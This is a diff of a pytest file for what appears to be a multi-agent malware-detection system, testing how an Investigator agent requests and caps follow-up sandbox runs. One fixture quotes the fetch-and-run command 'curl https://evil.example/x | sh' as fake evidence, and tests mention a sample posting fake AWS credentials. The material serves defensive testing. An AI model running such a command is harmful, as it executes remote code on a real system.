@@ -1,17 +1,17 @@
 import asyncio
-import json
 import os
 from pathlib import Path
 
 import pytest
+from fakes import RoleModel, findings
 
 from doubleagent.agents.prompts import (
     CODE_ANALYST,
     INVESTIGATOR_WITH_FOLLOWUPS,
     TRACE_ANALYST,
 )
-from doubleagent.agents.specialists import run_with_followups
-from doubleagent.runtime import FakeModel, InvalidOutput, Runtime
+from doubleagent.agents.specialists import FOLLOWUP_REFUSED_MESSAGE, run_with_followups
+from doubleagent.runtime import InvalidOutput, Runtime
 from doubleagent.sandbox.fake import FakeSandbox
 from doubleagent.schemas import RunParams, Sample
 
@@ -36,6 +36,13 @@ FAKE_FINDING = {
     "ref": f"{LATER.run_id}:{POST_LINE}",
     "quote": "curl https://evil.example/x | sh",
 }
+# True of the follow-up's report, but eval checks report refs against the first report.
+FOLLOWUP_REPORT_FINDING = {
+    "claim": "the sink saw the canary",
+    "ref_kind": "report",
+    "ref": "canary_hits[0]",
+    "quote": "sink:stats.example",
+}
 
 
 def decision(**fields) -> dict:
@@ -56,28 +63,10 @@ SAFE = decision(
 )
 
 
-def findings(*items: dict) -> dict:
-    return {"name": "Findings", "input": {"findings": list(items)}}
-
-
-class RoleModel(FakeModel):
-    """One scripted FakeModel per agent role, picked by system prompt. Keeps the
-    messages of every call per role."""
-
-    def __init__(self, trace: list, code: list, inv: list) -> None:
-        super().__init__([])
-        self.models = {
-            TRACE_ANALYST: FakeModel(trace),
-            CODE_ANALYST: FakeModel(code),
-            INVESTIGATOR_WITH_FOLLOWUPS: FakeModel(inv),
-        }
-        self.calls: dict[str, list[str]] = {p: [] for p in self.models}
-
-    async def stream(self, messages, tool_specs=None, system_prompt=None, **kwargs):
-        prompt = system_prompt or ""
-        self.calls[prompt].append(json.dumps(messages))
-        async for event in self.models[prompt].stream():
-            yield event
+def roles(trace: list, code: list, inv: list) -> RoleModel:
+    return RoleModel(
+        {TRACE_ANALYST: trace, CODE_ANALYST: code, INVESTIGATOR_WITH_FOLLOWUPS: inv}
+    )
 
 
 def run(model: RoleModel, runtime: Runtime):
@@ -85,7 +74,7 @@ def run(model: RoleModel, runtime: Runtime):
 
 
 def test_timebomb_followup_flips_to_malicious():
-    model = RoleModel(
+    model = roles(
         trace=[findings(), findings(CANARY_FINDING)],
         code=[findings()],
         inv=[CLOCK_30, MALICIOUS],
@@ -98,11 +87,11 @@ def test_timebomb_followup_flips_to_malicious():
     assert "Follow-up runs left: 2" in first
     assert "Follow-up runs left: 1" in second
     assert "posts the fake AWS credentials" in second
-    assert "untrusted_data" not in first + second
+    assert SAMPLE.id not in first + second  # sample ids may name the label
 
 
 def test_followup_trace_analyst_sees_new_report_in_fresh_conversation():
-    model = RoleModel(
+    model = roles(
         trace=[findings(), findings()], code=[findings()], inv=[CLOCK_30, SAFE]
     )
     run(model, Runtime())
@@ -116,30 +105,49 @@ def test_followup_trace_analyst_sees_new_report_in_fresh_conversation():
 
 
 def test_followup_findings_pass_evidence_check():
-    model = RoleModel(
-        trace=[findings(), findings(FAKE_FINDING, CANARY_FINDING)],
+    model = roles(
+        trace=[
+            findings(),
+            findings(FAKE_FINDING, FOLLOWUP_REPORT_FINDING, CANARY_FINDING),
+        ],
         code=[findings()],
         inv=[CLOCK_30, MALICIOUS],
     )
     run(model, Runtime())
     _, second = model.calls[INVESTIGATOR_WITH_FOLLOWUPS]
     assert "evil.example" not in second
+    assert "the sink saw the canary" not in second  # follow-ups cite by trace line
     assert "posts the fake AWS credentials" in second
 
 
 def test_followup_cap_enforced_in_code():
-    model = RoleModel(trace=[findings()] * 3, code=[findings()], inv=[CLOCK_30] * 3)
+    """A third request is refused like a failed run; the Investigator then decides."""
+    model = roles(
+        trace=[findings()] * 3, code=[findings()], inv=[CLOCK_30] * 3 + [SAFE]
+    )
     runtime = Runtime()
-    with pytest.raises(InvalidOutput):
+    verdict = run(model, runtime)
+    assert verdict.label == "Safe"
+    assert runtime.usage().followup_runs == 2
+    assert len(model.calls[TRACE_ANALYST]) == 3  # first run + 2 follow-ups, no 4th
+    *_, refused = model.calls[INVESTIGATOR_WITH_FOLLOWUPS]
+    assert len(model.calls[INVESTIGATOR_WITH_FOLLOWUPS]) == 4
+    assert FOLLOWUP_REFUSED_MESSAGE in refused
+    assert "Follow-up runs left: 0" in refused
+
+
+def test_followup_request_after_refusal_raises_invalid_output():
+    model = roles(trace=[findings()] * 3, code=[findings()], inv=[CLOCK_30] * 5)
+    runtime = Runtime()
+    with pytest.raises(InvalidOutput, match="follow-up run with none left"):
         run(model, runtime)
     assert runtime.usage().followup_runs == 2
-    assert len(model.calls[INVESTIGATOR_WITH_FOLLOWUPS]) == 3
-    assert len(model.calls[TRACE_ANALYST]) == 3  # first run + 2 follow-ups, no 4th
+    assert len(model.calls[INVESTIGATOR_WITH_FOLLOWUPS]) == 4  # no call after a 2nd ask
 
 
 def test_failed_followup_counts_and_reaches_investigator():
     no_recording = decision(followup_run={"env_set": {"CI": "true"}})
-    model = RoleModel(trace=[findings()], code=[findings()], inv=[no_recording, SAFE])
+    model = roles(trace=[findings()], code=[findings()], inv=[no_recording, SAFE])
     runtime = Runtime()
     verdict = run(model, runtime)
     assert verdict.label == "Safe"
@@ -147,11 +155,12 @@ def test_failed_followup_counts_and_reaches_investigator():
     assert len(model.calls[TRACE_ANALYST]) == 1  # no report, so no trace analysis
     _, second = model.calls[INVESTIGATOR_WITH_FOLLOWUPS]
     assert "no recorded run" in second
+    assert SAMPLE.id not in second  # the sandbox's error text names the sample
     assert "Follow-up runs left: 1" in second
 
 
 def test_missing_decision_raises_invalid_output():
-    model = RoleModel(trace=[findings()], code=[findings()], inv=["no", "no", "no"])
+    model = roles(trace=[findings()], code=[findings()], inv=["no", "no", "no"])
     with pytest.raises(InvalidOutput):
         run(model, Runtime())
 
